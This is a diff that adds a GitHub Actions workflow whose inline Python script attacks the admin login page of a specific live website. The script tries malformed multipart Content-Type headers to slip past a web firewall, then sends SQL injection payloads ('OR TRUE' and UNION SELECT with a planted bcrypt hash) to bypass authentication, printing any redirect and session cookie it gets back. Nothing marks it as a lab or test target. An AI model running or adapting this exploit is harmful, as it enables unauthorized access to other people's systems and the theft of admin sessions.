@@ -1,0 +1,43 @@
+name: loginmp
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Multipart MIME-confusion SQLi at admin login
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); URL='https://mining.aipopo.click/admin/login.php'
+          cts=['multipart/form-data; boundary={b}; type=image/png','multipart/form-data; boundary={b}; charset=image/png','multipart/form-data; boundary={b}; image/png','multipart/form-data; boundary={b}; charset=UTF-8; type=image/png','multipart/form-data; boundary={b}; foo=image/png']
+          def post(ct,u,p='x'):
+            bd='----mp'+str(time.time_ns())[-10:]
+            body=(f'--{bd}\r\nContent-Disposition: form-data; name="username"\r\n\r\n{u}\r\n'
+                  f'--{bd}\r\nContent-Disposition: form-data; name="password"\r\n\r\n{p}\r\n'
+                  f'--{bd}--\r\n').encode()
+            return requests.post(URL,data=body,headers={'User-Agent':'Mozilla/5.0','Content-Type':ct.format(b=bd)},timeout=15,verify=False,allow_redirects=False)
+          allowed=[]
+          for ct in cts:
+            try:
+              r=post(ct,"admin'/**/OR/**/TRUE-- -")
+              print('CT',repr(ct),r.status_code,r.headers.get('location'),len(r.content),repr(r.text[-100:]),flush=True)
+              if r.status_code!=403: allowed.append(ct)
+            except Exception as e: print('CT_ERR',repr(ct),repr(e),flush=True)
+            time.sleep(.4)
+          h='$2b$10$aGMFhYUpwy09OcKhhyDWi.5bB49AlxmC0HgUSGzoXERUOtLfsDHJO'
+          for ct in allowed:
+            for n in range(2,11):
+              vals=['1']+["'"+h+"'" for _ in range(n-1)]
+              for tail in ['-- -','#']:
+                u="zzz'/**/UNION/**/SELECT/**/"+','.join(vals)+'/**/'+tail
+                try:
+                  r=post(ct,u,'probe123')
+                  print('UNION',n,tail,repr(ct),r.status_code,r.headers.get('location'),len(r.content),flush=True)
+                  if r.status_code in (301,302) or r.headers.get('location'):
+                    print('SUCCESS',repr(u),r.headers.get('location'),r.headers.get('set-cookie'),flush=True); raise SystemExit(0)
+                except SystemExit: raise
+                except Exception as e: print('UNION_ERR',n,repr(e),flush=True)
+                time.sleep(.12)
+          PY
